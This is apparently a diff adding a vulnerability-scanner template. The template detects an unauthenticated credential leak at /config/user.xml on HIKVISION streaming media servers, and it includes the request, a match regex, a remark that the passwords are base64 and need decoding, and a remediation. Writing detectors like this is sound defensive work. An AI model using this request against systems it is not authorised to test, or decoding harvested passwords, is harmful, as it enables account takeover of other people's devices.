@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-hik-streaming-userxml-leak
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/config/user.xml"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "配置文件未做鉴权，直接返回用户名口令（base64）"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -100
+    Target: body
+    Condition: regex
+    Content: |-
+      <user name="[^"]+" password="
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-538
+CvssScore: '8.6'
+Fingerprint: 海康威视流媒体服务器
+Lang:
+  - java
+Tags:
+  - info-leak
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: HIKVISION 流媒体管理服务器 user.xml 账号密码泄漏漏洞
+    Description: |
+      HIKVISION 流媒体管理服务器 /config/user.xml 未做访问鉴权，直接返回含用户名与 base64 口令的用户配置。
+      判定依据：响应包含 <user name=... password=... 的 XML 结构，仅配置文件真实暴露时出现。
+      已知边界：口令字段为 base64 编码，需二次解码利用。
+    Solution: |
+      禁止 Web 直接访问 /config/user.xml；修改泄露的账号口令。
+  en:
+    Name: HIKVISION Streaming Media Server user.xml Credential Disclosure
+    Description: |
+      /config/user.xml requires no authentication and returns the user list with base64-encoded passwords. Detection: response contains <user name=... password=... XML structure.
+      Known limits: passwords are base64 encoded.
+    Solution: |
+      Block web access to /config/user.xml and rotate the exposed credentials.
